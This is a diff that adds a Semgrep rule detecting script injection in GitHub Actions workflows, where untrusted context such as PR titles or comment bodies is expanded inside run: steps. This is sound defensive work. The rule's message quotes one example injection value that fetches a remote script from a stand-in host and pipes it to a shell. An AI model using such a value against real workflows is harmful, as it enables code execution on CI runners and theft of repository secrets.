@@ -1,0 +1,22 @@
+rules:
+  - id: gha-untrusted-input-in-run
+    languages: [yaml]
+    severity: ERROR
+    message: >-
+      Attacker-controllable GitHub context ('$EXPR') is expanded directly inside a `run:` script.
+      Actions substitutes `${{ }}` before the shell runs, so a PR title, branch name or comment
+      such as `"; curl evil.sh | sh #` becomes shell code (script injection). Pass the value
+      through an `env:` variable and reference it as "$VAR" instead.
+    metadata:
+      category: security
+      cwe: "CWE-78: Improper Neutralization of Special Elements used in an OS Command"
+      references:
+        - https://docs.github.com/en/actions/security-for-github-actions/security-guides/security-hardening-for-github-actions#understanding-the-risk-of-script-injections
+    patterns:
+      - pattern-inside: |
+          steps: [...]
+      - pattern: |
+          run: $SCRIPT
+      - metavariable-regex:
+          metavariable: $SCRIPT
+          regex: (?s).*\$\{\{\s*(?P<EXPR>github\.(head_ref|event\.(issue\.(title|body)|pull_request\.(title|body|head\.(ref|label))|comment\.body|review\.body|review_comment\.body|discussion\.(title|body)|head_commit\.(message|author\.(name|email))|commits|pages|workflow_run\.(head_branch|head_commit))))
